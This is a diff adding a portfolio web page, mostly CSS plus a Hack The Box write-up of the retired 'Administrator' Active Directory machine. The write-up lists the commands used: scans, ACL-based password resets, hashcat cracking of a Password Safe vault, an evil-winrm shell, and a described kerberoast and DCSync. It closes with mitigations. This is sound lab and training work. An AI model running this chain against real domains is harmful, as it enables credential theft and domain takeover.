+  transition: color .2s;
+}
+.wu-clear:hover { color: var(--ui-red); }
+.wu-clear[hidden] { display: none; }
+
+.wu-tagrow {
+  display: flex;
+  flex-wrap: wrap;
+  gap: .4rem;
+  align-items: center;
+  margin: -.2rem 0 1.5rem;
+}
+.wu-tagrow-label {
+  font-family: var(--ui-mono);
+  font-size: .6rem;
+  letter-spacing: 1.5px;
+  text-transform: uppercase;
+  color: #6a6a6a;
+  margin-right: .2rem;
+}
+.wu-tagchip {
+  font-family: var(--ui-mono);
+  font-size: .64rem;
+  letter-spacing: .5px;
+  color: var(--ui-gray);
+  background: transparent;
+  border: 1px solid var(--ui-border);
+  padding: .18rem .5rem;
+  cursor: pointer;
+  transition: color .2s, border-color .2s, background .2s;
+}
+.wu-tagchip:hover { color: var(--ui-white); border-color: var(--ui-red-dim); }
+.wu-tagchip[aria-pressed="true"] {
+  color: var(--ui-white);
+  border-color: var(--ui-red);
+  background: rgba(192,57,43,0.16);
+}
+
+.wu-grid li.is-out { display: none; }
+.wu-empty {
+  grid-column: 1 / -1;
+  border: 1px dashed var(--ui-border);
+  padding: 2.5rem 1.5rem;
+  text-align: center;
+  font-family: var(--ui-mono);
+  font-size: .8rem;
+  color: var(--ui-gray);
+}
+.wu-empty strong { color: var(--ui-red); font-weight: 400; }
+.wu-empty[hidden] { display: none; }
+
+/* ---------- reduced motion ---------- */
+@media (prefers-reduced-motion: reduce) {
+  .js .reveal { opacity: 1; transform: none; transition: none; }
+  .scroll-progress { transition: none; }
+  .cmdk, .cmdk-overlay, .toast, .to-top { transition: none; }
+}
+
+/* ---------- refinements ---------- */
+.wu-search input::-webkit-search-cancel-button,
+.wu-search input::-webkit-search-decoration { -webkit-appearance: none; appearance: none; display: none; }
+.wu-search input[type="search"] { -webkit-appearance: none; appearance: none; }
+
+@media (max-width: 768px) {
+  .nav-links.open {
+    background: #0a0a0a;
+    box-shadow: 0 24px 48px rgba(0,0,0,0.65);
+  }
+  .nav-links.open .nav-cmd { padding-top: .8rem; }
+  .cmd-trigger { width: 100%; justify-content: center; }
+}
+
+/* ---------- hero status ---------- */
+.hero-status {
+  display: inline-flex;
+  align-items: center;
+  gap: .5rem;
+  font-family: var(--ui-mono);
+  font-size: .7rem;
+  letter-spacing: 1.2px;
+  text-transform: uppercase;
+  color: var(--ui-gray-lite);
+  border: 1px solid var(--ui-border);
+  background: rgba(192,57,43,0.06);
+  padding: .4rem .7rem;
+  margin: .2rem 0 1.1rem;
+}
+.hero-status .dot-live {
+  width: 6px; height: 6px;
+  border-radius: 50%;
+  background: var(--ui-red);
+  flex: none;
+  animation: live-pulse 2.6s ease-out infinite;
+}
+@keyframes live-pulse {
+  0%   { box-shadow: 0 0 0 0 rgba(231,76,60,0.55); }
+  70%  { box-shadow: 0 0 0 7px rgba(231,76,60,0); }
+  100% { box-shadow: 0 0 0 0 rgba(231,76,60,0); }
+}
+.hero-content > :nth-child(7) { animation-delay: .7s; }
+
+/* ---------- section lead ---------- */
+.section-lead {
+  color: var(--ui-gray-lite);
+  font-size: .95rem;
+  max-width: 62ch;
+  margin-bottom: 2rem;
+}
+
+/* ---------- capabilities ---------- */
+.cap-grid {
+  display: grid;
+  grid-template-columns: repeat(auto-fill, minmax(300px, 1fr));
+  gap: 1rem;
+}
+.cap-card {
+  background: var(--ui-panel-2);
+  border: 1px solid var(--ui-border);
+  padding: 1.25rem 1.3rem;
+  transition: border-color .25s, transform .25s;
+}
+.cap-card:hover { border-color: var(--ui-red-dim); transform: translateY(-3px); }
+.cap-head { display: flex; align-items: baseline; gap: .6rem; margin-bottom: .9rem; }
+.cap-num {
+  font-family: var(--ui-mono);
+  font-size: .68rem;
+  letter-spacing: 1px;
+  color: var(--ui-red);
+  flex: none;
+}
+.cap-card .skill-cat {
+  font-family: var(--ui-head);
+  font-size: 1.1rem;
+  font-weight: 600;
+  letter-spacing: .5px;
+  color: var(--ui-white);
+  margin: 0;
+}
+
+/* ---------- colophon ---------- */
+.colo-grid {
+  display: grid;
+  grid-template-columns: repeat(auto-fit, minmax(180px, 1fr));
+  gap: 1rem;
+  margin: 1.5rem 0;
+}
+.colo-item {
+  background: #101010;
+  border: 1px solid var(--ui-border);
+  border-top: 2px solid var(--ui-red-dim);
+  padding: 1.1rem 1.2rem;
+}
+.colo-k {
+  display: block;
+  font-family: var(--ui-head);
+  font-size: 1.4rem;
+  font-weight: 700;
+  line-height: 1.15;
+  color: var(--ui-red);
+}
+.colo-l {
+  display: block;
+  font-family: var(--ui-mono);
+  font-size: .64rem;
+  letter-spacing: 1.2px;
+  text-transform: uppercase;
+  color: var(--ui-gray);
+  margin-top: .4rem;
+}
+
+/* ---------- footer sitemap ---------- */
+.foot-grid {
+  width: 100%;
+  display: grid;
+  grid-template-columns: 1.4fr 1fr 1.2fr 1fr;
+  gap: 2rem;
+  text-align: left;
+  max-width: 1100px;
+  margin: 0 auto 2.2rem;
+}
+.foot-brand {
+  font-family: var(--ui-mono);
+  font-size: .95rem;
+  letter-spacing: 2px;
+  color: var(--ui-red);
+}
+.foot-note {
+  font-family: var(--ui-body);
+  font-size: .82rem;
+  line-height: 1.65;
+  color: var(--ui-gray);
+  margin-top: .7rem;
+}
+.foot-head {
+  font-family: var(--ui-mono);
+  font-size: .62rem;
+  letter-spacing: 2px;
+  text-transform: uppercase;
+  color: #6f6f6f;
+  margin-bottom: .7rem;
+}
+.foot-col a {
+  display: block;
+  font-family: var(--ui-body);
+  font-size: .85rem;
+  color: var(--ui-gray-lite);
+  text-decoration: none;
+  padding: .18rem 0;
+  transition: color .2s;
+}
+.foot-col a:hover { color: var(--ui-red); }
+.foot-bottom {
+  width: 100%;
+  display: flex;
+  justify-content: space-between;
+  gap: 1rem;
+  flex-wrap: wrap;
+  border-top: 1px solid var(--ui-border);
+  padding-top: 1.2rem;
+  max-width: 1100px;
+  margin: 0 auto;
+  font-family: var(--ui-mono);
+  font-size: .66rem;
+  letter-spacing: 1px;
+  color: #6f6f6f;
+}
+@media (max-width: 860px) {
+  .foot-grid { grid-template-columns: 1fr 1fr; gap: 1.6rem; }
+  .foot-bottom { flex-direction: column; gap: .4rem; }
+}
+
+/* ---------- tag row on small screens ---------- */
+.wu-tag-more {
+  display: none;
+  font-family: var(--ui-mono);
+  font-size: .64rem;
+  letter-spacing: .5px;
+  color: var(--ui-red);
+  background: transparent;
+  border: 1px dashed var(--ui-border);
+  padding: .18rem .5rem;
+  cursor: pointer;
+}
+@media (max-width: 768px) {
+  .wu-tag-more { display: inline-block; }
+  .wu-tagrow:not(.more) .wu-tagchip:nth-of-type(n+9) { display: none; }
+}
+
+</style>
+  <style>
+.draft-banner{position:sticky;top:0;z-index:50;background:#b45309;color:#0b0b0b;font:700 12px/1 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.14em;text-transform:uppercase;text-align:center;padding:9px 12px;border-bottom:2px solid #f59e0b}
+.paste{border:2px dashed #f59e0b;background:rgba(245,158,11,.08);border-radius:10px;padding:16px 18px;margin:6px 0}
+.paste b{display:block;font:700 13px/1.2 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.12em;text-transform:uppercase;color:#f59e0b;margin-bottom:6px}
+.paste span{color:#d6d6d6;font-size:14px}
+.paste-link{display:inline-block;border:2px dashed #f59e0b;color:#f59e0b;padding:9px 12px;font:12px/1 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.1em;text-transform:uppercase;background:rgba(245,158,11,.08)}
+.ach-ph{flex:1 1 100%;max-width:560px;border:2px dashed #f59e0b;border-radius:6px;background:rgba(245,158,11,.06);min-height:180px;display:grid;place-items:center;text-align:center;padding:18px;color:#f59e0b;font:12px/1.6 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.08em;text-transform:uppercase}
+.notes-note{color:#8f8f8f;font-size:13px;margin:0 0 10px}
+.hero-ico .term{font:700 clamp(1.4rem,4vw,2.2rem)/1 'Share Tech Mono',ui-monospace,monospace;color:#e74c3c}
+p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
+.diagram{background:var(--code-bg);border:1px solid #2a2a2a;border-left:3px solid #e74c3c;border-radius:10px;padding:16px 18px;font:13px/1.6 'Share Tech Mono',ui-monospace,monospace;color:#d6d6d6;overflow:auto;max-width:100%}
+.diagram .dl{color:#e74c3c}
+</style>
+</head>
+<body>
+<div class="site-bar">
+  <a class="site-bar-logo" href="index.html" aria-label="Ahmed Mahmoud, home">AM<span>//</span>PENTEST</a>
+  <div class="site-bar-links">
+    <span class="site-bar-read"></span>
+    <a href="writeups.html">All write-ups</a>
+    <a href="index.html#contact">Contact</a>
+  </div>
+</div>
+  <div class="container">
+    <section class="hero" aria-label="Machine summary">
+      <div class="hero-in">
+        <div class="hero-ico"><span class="term">&gt;_</span></div>
+        <div>
+          <p class="hero-k">Hack The Box // Machine write-up</p>
+          <h1>Administrator<span>.</span></h1>
+          <p class="hero-sub">Medium Windows Active Directory machine, one user to full domain compromise. Foothold to domain admin, by <strong>Svfear</strong>.</p>
+        </div>
+      </div>
+      <div class="hero-stats">
+        <div class="stat"><b>Windows</b><i>OS</i></div>
+        <div class="stat hot"><b>Medium</b><i>Difficulty</i></div>
+        <div class="stat"><b>AD</b><i>Environment</i></div>
+        <div class="stat"><b>Retired</b><i>Status</i></div>
+      </div>
+    </section>
+    <section class="card" aria-label="Key takeaways">
+      <h2 style="margin-top:0">Key takeaways</h2>
+      <ul class="take">
+        <li><strong>Full domain compromise from one low-privilege account.</strong> From the supplied user, through ACL abuse (GenericAll, GenericWrite), an offline-cracked password vault and a targeted kerberoast, to DCSync and the domain Administrator hash.</li>
+        <li><strong>Relevant to real work.</strong> Excessive Active Directory permissions, sensitive files on open shares and services, and crackable service-account passwords are everyday findings in real AD estates.</li>
+        <li><strong>Clean reporting.</strong> Flags and recovered passwords stay redacted and the chain maps as an attack-path graph.</li>
+      </ul>
+      <div class="chips"><span>Active Directory</span><span>BloodHound</span><span>ACL abuse</span><span>Kerberoasting</span><span>Password Safe cracking</span><span>DCSync</span></div>
+    </section>
+    <div class="card">
+      <nav class="toc"><a href="#s1">Attack Path Graph</a><a href="#s4">Notes</a><a href="#achievement">Achievement</a><a href="#references">References</a></nav>
+      <div style="margin-top:8px;color:var(--muted);font-size:14px;">Summary: Administrator is a Medium-rated Windows Active Directory machine (domain controller) on Hack The Box, now retired. The write-up below documents the path from a supplied low-privilege account to full domain compromise. Flags and recovered passwords are redacted.</div>
+      <div style="margin-top:10px;color:var(--muted);font-size:14px;">Skills demonstrated: Active Directory enumeration with BloodHound, ACL abuse, kerberoasting, offline password cracking, lateral movement and DCSync.</div>
+      <div style="margin-top:10px;color:var(--muted);font-size:14px;"><strong>Status:</strong> Solved 16 Apr 2025, machine rank #6491, 845 XP. Retired machine.</div>
+    </div>
+    <div class="card draft-content">
+<p><strong>TL;DR</strong></p>
+<p>AD enumeration (<code>administrator.htb</code>) starting with provided credentials (<code>Olivia</code>) → ACL enumeration revealing <code>GenericAll</code> over <code>michael</code> (password reset) → Forced password change on <code>benjamin</code> → FTP access &amp; cracking <code>Backup.psafe3</code> → Password spraying &amp; <code>evil-winrm</code> shell as <code>emily</code> → Targeted Kerberoasting on <code>ethan</code> via <code>GenericWrite</code> → DCSync rights as <code>ethan</code> for full domain compromise.</p>
+<hr />
+    </div>
+    <section id="s1" class="card">
+      <h2>Attack Path Graph</h2>
+      <div class="draft-content">
+<p>```text</p>
+<p>[Olivia (Initial Creds)]</p>
+<table><thead><tr><th></th></tr></thead><tbody><tr><td>GenericAll (Password Reset)</td></tr></tbody></table>
+<pre><code>v
+[michael]
+|
+|  Force Change Password
+v
+[benjamin] --(FTP: Backup.psafe3)--&gt; [Password Spray]
+|
+v
+[emily] (WinRM)
+|
+|  GenericWrite -&gt; Targeted Kerberoast
+v
+[ethan]
+|
+|  DCSync Replication
+v
+[Administrator / Domain]</code></pre>
+<p>1. Reconnaissance &amp; Initial Enumeration</p>
+<p>Target: administrator.htb (DC.administrator.htb, &lt;TARGET_IP&gt;)</p>
+<p>Port &amp; Service Scan</p>
+<p>A full TCP service/version scan against the target Domain Controller reveals open ports including 21 (FTP), 53 (DNS), 88 (Kerberos), 135 (MSRPC), 139 (NetBIOS), 389 (LDAP), 445 (SMB), 3268 (Global Catalog), and 5985 (WinRM), along with dynamic RPC/WCF ports:</p>
+<p>Bash</p>
+<p>nmap -sVC --version-all -T4 -Pn -vv -oA ./nmap/full_tcp_scan -p 21,53,88,135,139,389,445,464,593,636,3268,3269,5985,9389,47001,49664-49668,61892,62306,62311,62322,62336,62369 &lt;TARGET_IP&gt;</p>
+<p>DNS &amp; Anonymous Checks</p>
+<p>DNS queries (dnsrecon and gobuster dns) identify dc.administrator.htb and msdcs records, while zone transfer (AXFR) is refused:</p>
+<p>Bash</p>
+<pre><code>dnsrecon -n &lt;TARGET_IP&gt; -d administrator.htb</code></pre>
+<p>gobuster dns -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-110000.txt -t 100 -d administrator.htb -r &lt;TARGET_IP&gt;</p>
+<p>Unauthenticated/guest checks on FTP (21) and SMB (445) return login failures, disabled guest access, or STATUS_ACCESS_DENIED on shares and RID/user enumeration:</p>
+<p>Bash</p>
+<pre><code>ftp -A ftp://anonymous:''@&lt;TARGET_IP&gt;
+nxc smb &lt;TARGET_IP&gt; -u '' -p '' --shares
+nxc smb &lt;TARGET_IP&gt; -u '' -p '' --rid-brute</code></pre>
+<p>Plaintext</p>
+<p>[Attacker] --(FTP anon / SMB null/guest)--&gt; [DC :21, :445]</p>
+<table><thead><tr><th></th></tr></thead><tbody></tbody></table>
+<pre><code>+-- DNS (dnsrecon / gobuster) -------------&gt;+
+|
++-- Result: Access Denied / Disabled / No Zone Transfer</code></pre>
+<p>2. Domain Enumeration &amp; Privilege Escalation (Olivia → Michael → Benjamin)</p>
+<p>Starting from the initial credentials (Olivia:[REDACTED]), we sync system time with the DC so Kerberos authentication succeeds, configure /etc/krb5.conf, and dump domain information with ldeep and bloodhound-python:</p>
+<p>Bash</p>
+<pre><code>sudo ntpdate -u &lt;TARGET_IP&gt;</code></pre>
+<p>mkdir -p ldeep &amp;&amp; ldeep ldap -u "Olivia" -p "[REDACTED]" -d "administrator.htb" -s ldap://&lt;TARGET_IP&gt; all ldeep/</p>
+<pre><code>bloodhound-python -d administrator.htb -ns &lt;TARGET_IP&gt; -c all --zip -u "Olivia" -p "[REDACTED]"</code></pre>
+<p>From group and ACL analysis:</p>
+<pre><code>olivia, michael, and emily belong to Remote Management Users.</code></pre>
+<pre><code>benjamin belongs to the custom Share Moderators group.</code></pre>
+<pre><code>ethan holds DCSync privileges over the domain.</code></pre>
+<p>Olivia → Michael (Testing Dead Ends &amp; Resetting Password)</p>
+<p>Olivia has GenericAll over michael. Testing targeted Kerberoasting on michael produces a TGS ticket that does not crack cleanly, and attempting shadow credentials (bloodyAD add shadowCredentials followed by gettgtpkinit.py) fails with KDC_ERR_PADATA_TYPE_NOSUPP because ADCS is not installed on the DC.</p>
+<p>Using GenericAll to reset michael's password directly succeeds:</p>
+<p>Bash</p>
+<pre><code>net rpc password "Michael" "&lt;NEW_PASSWORD&gt;" -U "administrator.htb/Olivia%[REDACTED]" -S "&lt;TARGET_IP&gt;"
+nxc smb &lt;TARGET_IP&gt; -u "Michael" -p "&lt;NEW_PASSWORD&gt;" --shares</code></pre>
+<p>Michael → Benjamin</p>
+<p>Enumerating outbound control from michael shows michael can force a password change on benjamin:</p>
+<p>Bash</p>
+<pre><code>net rpc password "benjamin" "&lt;NEW_PASSWORD&gt;" -U "administrator.htb/Michael%&lt;NEW_PASSWORD&gt;" -S "&lt;TARGET_IP&gt;"
+nxc smb &lt;TARGET_IP&gt; -u "benjamin" -p "&lt;NEW_PASSWORD&gt;" --shares</code></pre>
+<p>Plaintext</p>
+<p>Olivia (GenericAll)</p>
+<table><thead><tr><th>-- Targeted Kerberoast -----&gt; [Ticket obtained, no crack]</th></tr></thead><tbody><tr><td>-- Shadow Credentials (PKINIT) -&gt; [KDC_ERR_PADATA_TYPE_NOSUPP / No ADCS]</td></tr></tbody></table>
+<pre><code>+-- Password Reset (SMB/RPC) --&gt; [Success: michael]
+|
++-- Force Change Password --&gt; [Success: benjamin]</code></pre>
+<p>3. FTP Loot, Backup.psafe3 Cracking &amp; Access as Emily</p>
+<p>Listing FTP (21) as benjamin uncovers Backup.psafe3 (a Password Safe v3 database). We mirror it locally with lftp and crack the master password with hashcat (-m 5200):</p>
+<p>Bash</p>
+<pre><code>nxc ftp &lt;TARGET_IP&gt; -u "benjamin" -p "&lt;NEW_PASSWORD&gt;" --ls</code></pre>
+<p>mkdir -p loot/ftp &amp;&amp; lftp &lt;TARGET_IP&gt; -u "benjamin,&lt;NEW_PASSWORD&gt;" -e 'set ftp:list-options -a; mirror . ./loot/ftp --parallel=40 --only-newer; bye'</p>
+<pre><code>file loot/ftp/Backup.psafe3
+hashcat loot/ftp/Backup.psafe3 /opt/wordlists/rockyou.txt -m 5200</code></pre>
+<p>Exporting the database entries and extracting username:password pairs yields credentials for multiple users (including alexander, emily, and emma):</p>
+<p>Bash</p>
+<pre><code>cat ./loot/Backup.txt | awk '{print $3":"$4}' | tail -n +2 | tee ./loot/Backup.txt.creds</code></pre>
+<p>Spraying the recovered passwords across enabled domain users confirms valid credentials for emily. Connecting over WinRM (5985) with evil-winrm gives shell access and user.txt:</p>
+<p>Bash</p>
+<pre><code>evil-winrm -i &lt;TARGET_IP&gt; -u "emily" -p "[REDACTED]"
+type C:\Users\emily\Desktop\user.txt</code></pre>
+      </div>
+    </section>
+    <section id="s4" class="card">
+      <h2>Notes</h2>
+            <div class="draft-content">
+<pre><code># Flag: [REDACTED]</code></pre>
+<p>Plaintext</p>
+<pre><code>benjamin --(FTP :21)--&gt; Backup.psafe3 --(hashcat -m 5200)--&gt; Vault Creds
+|
+(Password Spray) v
+[emily] --(WinRM :5985)--&gt; user.txt</code></pre>
+<p>4. Lateral Movement to Ethan &amp; DCSync (Domain Compromise)</p>
+<p>From emily, ACL enumeration shows GenericWrite permissions over ethan, enabling a targeted Kerberoasting attack against ethan to request a service ticket and crack ethan's credentials offline.</p>
+<p>With valid credentials for ethan, we leverage ethan's DCSync rights over administrator.htb to replicate domain password hashes—including the Administrator account—completing full domain compromise.</p>
+<p>Plaintext</p>
+<pre><code>emily --(GenericWrite)--&gt; set SPN on ethan --&gt; TGS Request --&gt; Crack Hash
+|
+v
+[ethan]
+|
+(DCSync Rights over Domain)
+v
+[Administrator NTLM Hash]</code></pre>
+<p>Mitigations &amp; Lessons Learned</p>
+<pre><code>Audit Delegated ACLs &amp; High-Privilege Rights: Periodically review GenericAll, GenericWrite, forced password-change permissions, and DCSync rights across AD objects, and remove unnecessary privileges.</code></pre>
+<pre><code>Keep Credential Vaults Off Shared/FTP Services: Do not store Password Safe (.psafe3) or similar credential databases on accessible network services with weak master passwords, and avoid password reuse across accounts.</code></pre>
+<pre><code>Harden Kerberos &amp; Service Accounts: Enforce strong, randomly generated passwords on all service/Kerberoastable accounts and monitor unusual SPN modifications or directory replication (DCSync) requests.</code></pre>
+      </div>
+    </section>
+    <section id="achievement" class="card">
+      <h2>Achievement</h2>
+      <div class="ach" style="display:block">
+        <a class="ach-card" href="https://labs.hackthebox.com/achievement/machine/168485/634" rel="noopener"><img src="data:image/jpeg;base64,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